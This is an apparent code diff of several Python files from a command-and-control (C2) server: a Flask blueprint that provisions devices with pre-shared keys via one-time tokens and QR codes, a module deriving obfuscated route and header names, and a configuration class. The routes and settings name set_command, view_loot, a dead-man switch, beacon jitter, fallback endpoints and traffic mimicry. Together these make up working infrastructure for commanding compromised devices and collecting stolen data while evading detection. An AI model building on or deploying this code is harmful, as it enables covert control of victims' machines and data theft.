+        error_correction=qrcode.constants.ERROR_CORRECT_M,
+        box_size=8,
+        border=2,
+    )
+    qr.add_data(data)
+    qr.make(fit=True)
+    img = qr.make_image(image_factory=SvgPathImage)
+    buf = io.BytesIO()
+    img.save(buf)
+    return buf.getvalue().decode()
+===SPLIT===
+"""
+Provisioning blueprint.
+
+Public:
+  GET  /provision/<token>            — encrypted blob (once)
+  GET  /provision/<token>/qr.png     — QR PNG
+  GET  /provision/<token>/qr.svg     — QR SVG
+
+Admin (under /ui/provision):
+  GET  /ui/provision/                — list
+  GET  /ui/provision/new             — create one
+  POST /ui/provision/new
+  POST /ui/provision/<id>/revoke
+  POST /ui/provision/bulk
+  POST /ui/provision/purge
+"""
+
+from __future__ import annotations
+
+import logging
+import base64
+import json as _json
+from datetime import datetime
+
+from flask import (
+    Blueprint, request, jsonify, render_template, g, Response, abort,
+)
+from sqlalchemy import desc
+from cryptography.hazmat.primitives.ciphers.aead import AESGCM
+
+from extensions import db
+from config import Config
+from models import ProvisioningToken
+from provisioning.service import (
+    create_device, consume_token, revoke_token, purge_expired,
+    bulk_create, render_qr_png, render_qr_svg, _bootstrap_key,
+)
+from dashboard.blueprint import require_role
+from validation import valid_device_id, as_int, as_str
+
+logger = logging.getLogger("C2-ProvisioningBP")
+
+provisioning_bp = Blueprint(
+    "provisioning", __name__,
+    template_folder="templates",
+)
+
+
+@provisioning_bp.route("/provision/<token>", methods=["GET", "POST"])
+def provision_fetch(token: str):
+    ip = request.headers.get("X-Forwarded-For", request.remote_addr or "")
+    payload = consume_token(token, ip)
+    if payload is None:
+        return jsonify({"err": "invalid_or_expired"}), 404
+    row = ProvisioningToken.query.filter_by(token=token).first()
+    return jsonify({
+        "blob": row.blob,
+        "nonce": row.nonce,
+        "kdf": "hkdf-sha256",
+        "alg": "AES-256-GCM",
+        "aad": "c2-provision-v1",
+    })
+
+
+@provisioning_bp.route("/provision/<token>/qr.png", methods=["GET"])
+def provision_qr_png(token: str):
+    row = ProvisioningToken.query.filter_by(token=token).first()
+    if row is None or row.consumed_at is not None:
+        abort(404)
+    if row.expires_at < datetime.utcnow():
+        abort(410)
+    url = f"{Config.PUBLIC_URL.rstrip('/')}/provision/{token}"
+    png = render_qr_png(url)
+    return Response(png, mimetype="image/png",
+                    headers={"Cache-Control": "no-store"})
+
+
+@provisioning_bp.route("/provision/<token>/qr.svg", methods=["GET"])
+def provision_qr_svg(token: str):
+    row = ProvisioningToken.query.filter_by(token=token).first()
+    if row is None or row.consumed_at is not None:
+        abort(404)
+    if row.expires_at < datetime.utcnow():
+        abort(410)
+    url = f"{Config.PUBLIC_URL.rstrip('/')}/provision/{token}"
+    svg = render_qr_svg(url)
+    return Response(svg, mimetype="image/svg+xml",
+                    headers={"Cache-Control": "no-store"})
+
+
+@provisioning_bp.route("/ui/provision/", methods=["GET"])
+@require_role("admin")
+def provision_list():
+    rows = ProvisioningToken.query.order_by(
+        desc(ProvisioningToken.created_at)).limit(500).all()
+    return render_template("provision_list.html", tokens=rows,
+                           public_url=Config.PUBLIC_URL)
+
+
+@provisioning_bp.route("/ui/provision/new", methods=["GET", "POST"])
+@require_role("admin")
+def provision_new():
+    if request.method == "GET":
+        return render_template("provision_new.html",
+                               public_url=Config.PUBLIC_URL)
+
+    data = request.form if request.form else (request.get_json(silent=True) or {})
+    device_id = as_str(data.get("device_id"), 64)
+    ttl_hours = as_int(data.get("ttl_hours", 24), 1, 720) or 24
+    if not device_id or not valid_device_id(device_id):
+        return jsonify({"err": "invalid_device_id"}), 400
+
+    try:
+        row, url = create_device(
+            device_id,
+            created_by=g.operator.username,
+            ttl_hours=ttl_hours,
+        )
+    except ValueError as e:
+        return jsonify({"err": str(e)}), 400
+
+    nonce = base64.b64decode(row.nonce)
+    ct = base64.b64decode(row.blob)
+    pt = AESGCM(_bootstrap_key()).decrypt(nonce, ct, b"c2-provision-v1")
+    payload = _json.loads(pt.decode())
+
+    return render_template(
+        "provision_show.html",
+        device_id=device_id,
+        psk=payload["psk"],
+        token=row.token,
+        url=url,
+        expires_at=row.expires_at,
+    )
+
+
+@provisioning_bp.route("/ui/provision/<int:tok_id>", methods=["GET"])
+@require_role("admin")
+def provision_show(tok_id: int):
+    row = db.session.get(ProvisioningToken, tok_id)
+    if row is None:
+        abort(404)
+    url = f"{Config.PUBLIC_URL.rstrip('/')}/provision/{row.token}"
+    return render_template("provision_show_existing.html",
+                           token=row, url=url)
+
+
+@provisioning_bp.route("/ui/provision/<int:tok_id>/revoke",
+                       methods=["POST"])
+@require_role("admin")
+def provision_revoke(tok_id: int):
+    row = db.session.get(ProvisioningToken, tok_id)
+    if row is None:
+        abort(404)
+    revoke_token(row.token)
+    return jsonify({"ok": True})
+
+
+@provisioning_bp.route("/ui/provision/bulk", methods=["GET", "POST"])
+@require_role("admin")
+def provision_bulk():
+    if request.method == "GET":
+        return render_template("provision_bulk.html")
+
+    data = request.get_json(silent=True) or {}
+    count = as_int(data.get("count"), 1, 500)
+    prefix = as_str(data.get("prefix", "device_"), 32) or "device_"
+    if count is None:
+        return jsonify({"err": "invalid_count"}), 400
+
+    results = bulk_create(count, prefix=prefix,
+                          created_by=g.operator.username)
+    return jsonify({
+        "ok": True,
+        "count": len(results),
+        "items": [
+            {"device_id": d, "psk": p, "url": u} for d, p, u in results
+        ],
+    })
+
+
+@provisioning_bp.route("/ui/provision/purge", methods=["POST"])
+@require_role("admin")
+def provision_purge():
+    n = purge_expired()
+    return jsonify({"ok": True, "removed": n})
+===SPLIT===
+from config import Config
+from crypto_layer import derive_route, derive_header
+
+
+def _r(name: str) -> str:
+    return derive_route(Config.ROUTE_SEED, name)
+
+
+def _h(name: str) -> str:
+    return derive_header(Config.ROUTE_SEED, name)
+
+
+ROUTES = {
+    "health":          _r("health"),
+    "handshake":       _r("handshake"),
+    "poll":            _r("poll"),
+    "ack":             _r("ack"),
+    "report":          _r("report"),
+    "chunk_begin":     _r("chunk_begin"),
+    "chunk_append":    _r("chunk_append"),
+    "chunk_commit":    _r("chunk_commit"),
+    "chunk_abort":     _r("chunk_abort"),
+    "batch":           _r("batch"),
+    "operator_login":  _r("operator_login"),
+    "set_command":     _r("set_command"),
+    "view_loot":       _r("view_loot"),
+    "request_decrypt": _r("request_decrypt"),
+    "decrypt_status":  _r("decrypt_status"),
+    "dashboard":       _r("dashboard"),
+    "deadman":         _r("deadman"),
+    "attest":          _r("attest"),
+    "audit_anchor":    _r("audit_anchor"),
+    "audit_verify":    _r("audit_verify"),
+}
+
+HEADERS = {
+    "device_id":  _h("device_id"),
+    "psk":        _h("psk"),
+    "timestamp":  _h("timestamp"),
+    "counter":    _h("counter"),
+    "signature":  _h("signature"),
+    "protocol":   _h("protocol"),
+    "session":    _h("session"),
+    "request_id": _h("request_id"),
+    "sealed_id":  _h("sealed_id"),
+    "attestation": _h("attestation"),
+}
+===SPLIT===
+import os
+import base64
+import logging
+
+logger = logging.getLogger("C2-Config")
+
+
+def _fail(msg: str):
+    raise SystemExit(f"FATAL: {msg}")
+
+
+def _require(name: str) -> str:
+    v = os.environ.get(name)
+    if not v:
+        _fail(f"required env var {name} is not set")
+    return v
+
+
+def _decode_b64_key(name: str, expected_len: int = 32) -> bytes:
+    raw = _require(name)
+    try:
+        key = base64.b64decode(raw, validate=True)
+    except Exception:
+        _fail(f"{name} must be valid Base64")
+    if len(key) != expected_len:
+        _fail(f"{name} must decode to exactly {expected_len} bytes")
+    return key
+
+
+class Config:
+    ENV = os.environ.get("C2_ENV", "development")
+    REGION = os.environ.get("C2_REGION", "primary")
+
+    MASTER_KEY: bytes = _decode_b64_key("C2_MASTER_KEY")
+    ROUTE_SEED: bytes = _decode_b64_key("C2_ROUTE_SEED")
+    RATCHET_SEED: bytes = _decode_b64_key("C2_RATCHET_SEED")
+    AUDIT_SIGN_KEY: bytes = _decode_b64_key("C2_AUDIT_SIGN_KEY")
+
+    PROTOCOL_MIN = int(os.environ.get("C2_PROTOCOL_MIN", 3))
+    PROTOCOL_MAX = int(os.environ.get("C2_PROTOCOL_MAX", 4))
+    CURRENT_WIRE_VERSION = 2
+    CURRENT_RATCHET_VERSION = 1
+
+    SQLALCHEMY_DATABASE_URI = os.environ.get("C2_DB_URI", "")
+    SQLALCHEMY_TRACK_MODIFICATIONS = False
+    SQLALCHEMY_ENGINE_OPTIONS = {
+        "pool_pre_ping": True,
+        "pool_size": int(os.environ.get("C2_DB_POOL_SIZE", 20)),
+        "max_overflow": int(os.environ.get("C2_DB_MAX_OVERFLOW", 40)),
+        "pool_recycle": 1800,
+        "pool_timeout": 30,
+    }
+
+    MAX_CONTENT_LENGTH = int(os.environ.get("C2_MAX_REQUEST_BYTES", 16 * 1024 * 1024))
+    MAX_LOOT_BYTES = int(os.environ.get("C2_MAX_LOOT_BYTES", 32 * 1024 * 1024))
+    MAX_COMMAND_LEN = int(os.environ.get("C2_MAX_COMMAND_LEN", 512))
+    MAX_QUEUE_DEPTH = int(os.environ.get("C2_MAX_QUEUE_DEPTH", 64))
+    MAX_COMMAND_RESULT_BYTES = int(os.environ.get("C2_MAX_CMD_RESULT_BYTES", 262144))
+    MAX_BATCH_OPS = int(os.environ.get("C2_MAX_BATCH_OPS", 32))
+    MAX_PAGE_SIZE = int(os.environ.get("C2_MAX_PAGE_SIZE", 200))
+
+    CHUNK_SIZE_BYTES = int(os.environ.get("C2_CHUNK_SIZE", 1048576))
+    CHUNK_SESSION_TTL = int(os.environ.get("C2_CHUNK_TTL", 1800))
+    CHUNK_ROOT = os.environ.get("C2_CHUNK_ROOT", "/tmp/c2-chunks")
+    CHUNK_MAX_TOTAL_BYTES = int(os.environ.get("C2_CHUNK_MAX_TOTAL", 512 * 1024 * 1024))
+
+    REPLAY_WINDOW_SECONDS = int(os.environ.get("C2_REPLAY_WINDOW", 120))
+    DELIVERY_TIMEOUT_SECONDS = int(os.environ.get("C2_DELIVERY_TIMEOUT", 300))
+    LOOT_VIEW_TTL_SECONDS = int(os.environ.get("C2_LOOT_VIEW_TTL", 180))
+    OPERATOR_SESSION_TTL = int(os.environ.get("C2_OP_SESSION_TTL", 600))
+    PSK_MAX_AGE_DAYS = int(os.environ.get("C2_PSK_MAX_AGE_DAYS", 30))
+    RATCHET_MAX_SKIP = int(os.environ.get("C2_RATCHET_MAX_SKIP", 64))
+
+    RATELIMIT_STORAGE_URI = os.environ.get("C2_RATELIMIT_STORAGE", "memory://")
+    RATELIMIT_DEFAULT = os.environ.get("C2_RATELIMIT_DEFAULT", "300/minute")
+    WS_MSG_PER_MINUTE = int(os.environ.get("C2_WS_MSG_PER_MINUTE", 240))
+
+    REQUIRE_TLS = os.environ.get("C2_REQUIRE_TLS", "0") == "1"
+    TRUSTED_PROXY_COUNT = int(os.environ.get("C2_TRUSTED_PROXY_COUNT", 1))
+    HSTS_MAX_AGE = int(os.environ.get("C2_HSTS_MAX_AGE", 63072000))
+
+    BEACON_MIN_INTERVAL = int(os.environ.get("C2_BEACON_MIN", 20))
+    BEACON_MAX_INTERVAL = int(os.environ.get("C2_BEACON_MAX", 1200))
+    BEACON_JITTER_PCT = float(os.environ.get("C2_BEACON_JITTER", 0.40))
+
+    PAD_ALIGNMENT = int(os.environ.get("C2_PAD_ALIGNMENT", 0))
+
+    DEADMAN_TIMEOUT_SECONDS = int(os.environ.get("C2_DEADMAN_TIMEOUT", 43200))
+    DEADMAN_THRESHOLD = int(os.environ.get("C2_DEADMAN_THRESHOLD", 3))
+    DEADMAN_TOTAL_SHARES = int(os.environ.get("C2_DEADMAN_TOTAL_SHARES", 5))
+    DEADMAN_COMMITMENT: bytes = base64.b64decode(
+        os.environ.get("C2_DEADMAN_COMMITMENT",
+                       base64.b64encode(b"\x00" * 32).decode())
+    )
+
+    FALLBACK_ENDPOINTS = [
+        e.strip() for e in os.environ.get("C2_FALLBACK_ENDPOINTS", "").split(",") if e.strip()
+    ]
+    MIMIC_PROFILE = os.environ.get("C2_MIMIC_PROFILE", "")
+
+    ATTESTATION_REQUIRED = os.environ.get("C2_ATTESTATION_REQUIRED", "0") == "1"
+    ATTESTATION_PROVIDER = os.environ.get("C2_ATTESTATION_PROVIDER", "play_integrity")
+    ATTESTATION_AUDIENCE = os.environ.get("C2_ATTESTATION_AUDIENCE", "")
+
+    KMS_PROVIDER = os.environ.get("C2_KMS_PROVIDER", "")
+    KMS_KEY_ID = os.environ.get("C2_KMS_KEY_ID", "")
+    KMS_URL = os.environ.get("C2_KMS_URL", "")
+    PKCS11_MODULE = os.environ.get("C2_PKCS11_MODULE", "")
+    PKCS11_TOKEN = os.environ.get("C2_PKCS11_TOKEN", "")
+    PKCS11_KEY_LABEL = os.environ.get("C2_PKCS11_KEY_LABEL", "c2-kek")
+    PKCS11_PIN = os.environ.get("C2_PKCS11_PIN", "")
+
+    PQ_ENABLED = os.environ.get("C2_PQ_ENABLED", "0") == "1"
+    PQ_ALG = os.environ.get("C2_PQ_ALG", "ML-KEM-768")
+
+    TRANSPARENCY_LOG_URL = os.environ.get("C2_TRANSPARENCY_LOG_URL", "")
+
+    WEBAUTHN_ORIGIN = os.environ.get("C2_WEBAUTHN_ORIGIN", "http://127.0.0.1:5000")
+    WEBAUTHN_RP_ID = os.environ.get("C2_WEBAUTHN_RP_ID", "127.0.0.1")
+
+    AUDIT_ANCHOR_INTERVAL = int(os.environ.get("C2_AUDIT_ANCHOR_INTERVAL", 300))
+
+    CELERY_BROKER_URL = os.environ.get("C2_CELERY_BROKER", "memory://")
+    CELERY_RESULT_BACKEND = os.environ.get("C2_CELERY_RESULT", "cache+memory://")
+    DECRYPT_CACHE_TTL = int(os.environ.get("C2_DECRYPT_CACHE_TTL", 120))
+
+    CLEANUP_INTERVAL_SECONDS = int(os.environ.get("C2_CLEANUP_INTERVAL", 60))
+
+    PUBLIC_URL = os.environ.get("C2_PUBLIC_URL", "http://127.0.0.1:5000")
+
+    if ENV == "production":
+        if not SQLALCHEMY_DATABASE_URI:
+            _fail("C2_DB_URI is required when C2_ENV=production")
+        if SQLALCHEMY_DATABASE_URI.startswith("sqlite"):
+            _fail("SQLite is not allowed when C2_ENV=production")
+        if RATELIMIT_STORAGE_URI.startswith("memory"):
+            _fail("memory:// rate-limit storage is not allowed when C2_ENV=production")
+        if not REQUIRE_TLS:
+            _fail("C2_REQUIRE_TLS must be enabled in production")
+    elif not SQLALCHEMY_DATABASE_URI:
+        # SQLite path with forward slashes; works on Windows and Linux.
+        here = os.path.dirname(os.path.abspath(__file__)).replace("\\", "/")
+        SQLALCHEMY_DATABASE_URI = f"sqlite:///{here}/c2_dev.db"
+
